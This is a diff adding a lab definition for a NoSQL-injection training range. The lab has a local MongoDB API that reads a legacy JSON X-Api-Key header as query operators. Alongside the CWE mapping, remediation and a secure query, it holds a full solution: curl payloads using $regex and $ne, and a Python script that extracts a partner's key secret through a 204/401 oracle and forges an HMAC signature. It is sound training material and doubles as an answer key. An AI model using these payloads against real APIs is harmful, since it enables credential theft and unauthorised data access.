@@ -1,0 +1,140 @@
+# REST-VH-02: One bit per key. Lab data for the NoSQLi Range academy.
+id: REST-VH-02
+order: 49
+title: One bit per key
+category: rest-api
+technique: boolean
+api: rest
+api_entry: http://127.0.0.1:8680/api/v2 (OpenAPI document /api/v2/openapi.json)
+difficulty: Very Hard
+engine: mongodb
+engine_version: MongoDB 8.0.38
+cwe:
+  primary: CWE-943
+  related:
+  - CWE-204
+  - CWE-287
+summary: 'The partner API still reads the SDK 1.x credentials object from X-Api-Key and puts its values into the key lookup. /partner/ping
+  answers 204 or 401: one bit per question about a key''s id and secret. The statements need a signature made with the secret itself.'
+scenario: 'Carrier partners read their monthly statements with GET /api/v2/partner/statements: an API key and a signed request, as the
+  OpenAPI document describes. GET /api/v2/partner/ping checks a key. Northbound Freight is a carrier partner; you have no key.'
+objective: Read Northbound Freight's statements with a correctly signed request.
+application:
+  feature: Partner API keys and statements (app API v2)
+  route: GET /api/v2/partner/ping, GET /api/v2/partner/statements
+  vulnerable_parameter: X-Api-Key header (the SDK 1.x JSON credentials object)
+  other_parameters:
+  - X-Timestamp
+  - X-Signature
+  query_context: 'Filter values of id and secret in partner_keys.findOne({ id, secret, active: true })'
+  start: /developers
+query:
+  vulnerable: 'db.partner_keys.findOne({ id: "pk_live_northbound", secret: { $regex: "^5f[0-7]" }, active: true })'
+  secure: 'db.partner_keys.findOne({ id: { $eq: "pk_live_northbound" }, active: true })   // then a constant-time compare of the 32
+    hex digits'
+learning_objectives:
+- Find a second input format in an error message and test it.
+- Turn a 204/401 answer into a boolean oracle and extract a value with a script.
+- Sign a request with HMAC-SHA256 once the secret is known.
+prerequisites:
+- BOOL-01 and REST-09 help.
+- curl. Python 3 with requests for the solution script (NM2_COOKIE="$C" python3 solve.py).
+accounts:
+- username: (none)
+  password: (none)
+  role: 'Any visitor: no account is needed'
+completion:
+  rule: target_documents_returned
+  condition: The partner API returned Northbound Freight's statements to a correctly signed request.
+  evidence: The shop reports the ids of the statements it returned; the validator compares them with Northbound Freight's statements.
+reset:
+  procedure: Rebuilds nm2_lab_restvh02 with new partner key secrets. Your progress is kept.
+  scope:
+  - mongodb
+secure_implementation:
+  reference: services/shop/src/features/api-hard.js (region NM2:REST-VH-02 secure, credentialsOf, findKey)
+  summary: Only the documented key format is read. The key is found by its exact id and the secret is compared in the shop, in constant
+    time, so no question about the secret reaches the database.
+code:
+  region: NM2:REST-VH-02
+  vulnerable: services/shop/src/vulnerable/restvh02-partner-key.js
+  secure: services/shop/src/features/api-hard.js
+source_to_sink:
+- 'Source: the X-Api-Key header of /api/v2/partner/ping and /api/v2/partner/statements.'
+- credentialsOf() parses a header that starts with { as JSON (the SDK 1.x credentials object).
+- 'Sink: partner_keys.findOne({ id: cred.id, secret: cred.secret, active: true }).'
+- 'Observed: 204 or 401 from /partner/ping; the statements once the request is signed with the stored secret.'
+root_cause: A legacy credentials format is still parsed, and its values are used as query values without a type check; the lookup compares
+  the secret in the database instead of in the application.
+remediation:
+- Retire old credential formats, or type-check every value they carry.
+- Find the key by its id with $eq and compare the secret in constant time in the application.
+- Rate-limit and alert on failed key checks.
+hints:
+- Send a malformed X-Api-Key and read the error carefully.
+- The SDK 1.x credentials object is JSON. What happens when one of its values is an object?
+- 'Ask /partner/ping questions with $regex: the key id after pk_live_, then the 32 hex digits of the secret. Then sign.'
+solution:
+  walkthrough:
+  - text: 'Copy the Cookie header of any NexaMart2 request in the browser where you launched the lab into $C (it binds your requests
+      to this lab instance). The partner endpoints are in the OpenAPI document. A malformed key gets an error that names the old SDK''s
+      format:'
+    code: 'curl -s -H "Cookie: $C" -H ''X-Api-Key: x'' http://127.0.0.1:8680/api/v2/partner/ping'
+  - text: 'Send a JSON credentials object whose values are operators. 204 means a key matched, 401 that none did:'
+    code: |-
+      curl -s -o /dev/null -w '%{http_code}\n' -H "Cookie: $C" -H 'X-Api-Key: {"id": {"$regex": "^pk_live_"}, "secret": {"$ne": ""}}' http://127.0.0.1:8680/api/v2/partner/ping
+      204
+  - text: 'Bisect the key id letter by letter, then the secret four questions per hex digit (about 190 requests). Sign "GET\n/api/v2/partner/statements\n<timestamp>"
+      with HMAC-SHA256 keyed with the secret. The statements come back and the lab is solved; in the secure build the credentials object
+      is refused at the first question. The complete solution script:'
+    code: |-
+      # REST-VH-02 solution (Python 3 with requests). NM2_COOKIE: the Cookie header of the browser where you launched the lab.
+      import os, re, sys, requests
+
+      SHOP = os.environ.get("NM2_SHOP", "http://127.0.0.1:8680")
+      s = requests.Session()
+      for part in os.environ["NM2_COOKIE"].split(";"):  # keep the lab launch cookies, sign in afresh
+          name, _, value = part.strip().partition("=")
+          if name in ("nexamart2_lab", "nexamart2_build"):
+              s.cookies.set(name, value)
+
+      import hashlib, hmac, json, time
+
+      PING = SHOP + "/api/v2/partner/ping"
+
+
+      def ok(credentials):  # the SDK 1.x credentials object; 204 = a key matches, 401 = none does
+          return s.get(PING, headers={"X-Api-Key": json.dumps(credentials)}).status_code == 204
+
+
+      def bisect(prefix_question, alphabet):  # the one character of `alphabet` that comes next
+          cands = alphabet
+          while len(cands) > 1:
+              half = cands[: len(cands) // 2]
+              cands = half if prefix_question(half) else cands[len(cands) // 2:]
+          return cands
+
+
+      if not ok({"id": {"$regex": "^pk_live_"}, "secret": {"$ne": ""}}):
+          sys.exit("the credentials object is not read as a query")
+      key_id = "pk_live_"
+      while not ok({"id": key_id, "secret": {"$ne": ""}}):
+          key_id += bisect(lambda h: ok({"id": {"$regex": "^" + re.escape(key_id) + "[" + h + "]"}, "secret": {"$ne": ""}}),
+                           "abcdefghijklmnopqrstuvwxyz_")
+          if len(key_id) > 30:
+              sys.exit("no key id found")
+      secret = ""
+      for _ in range(32):
+          secret += bisect(lambda h: ok({"id": key_id, "secret": {"$regex": "^" + secret + "[" + h + "]"}}), "0123456789abcdef")
+      if not ok({"id": key_id, "secret": secret}):
+          sys.exit("the secret was not confirmed")
+      print("key", key_id, secret)
+      ts = str(int(time.time()))
+      sig = hmac.new(secret.encode(), f"GET\n/api/v2/partner/statements\n{ts}".encode(), hashlib.sha256).hexdigest()
+      r = s.get(SHOP + "/api/v2/partner/statements", headers={"X-Api-Key": f"{key_id}.{secret}", "X-Timestamp": ts, "X-Signature": sig})
+      print(r.status_code, r.text[:600])
+      if r.status_code != 200:
+          sys.exit(1)
+database_notes: 'Every question is one findOne with { secret: { $regex: "^<known>[<half>]" } }. Hex needs four questions per digit,
+  so the 32-digit secret takes 128; the signature proves the secret was recovered, not just matched.'
+regression_test: tests/e2e/test_labs.py::test_exploit[REST-VH-02-vulnerable]
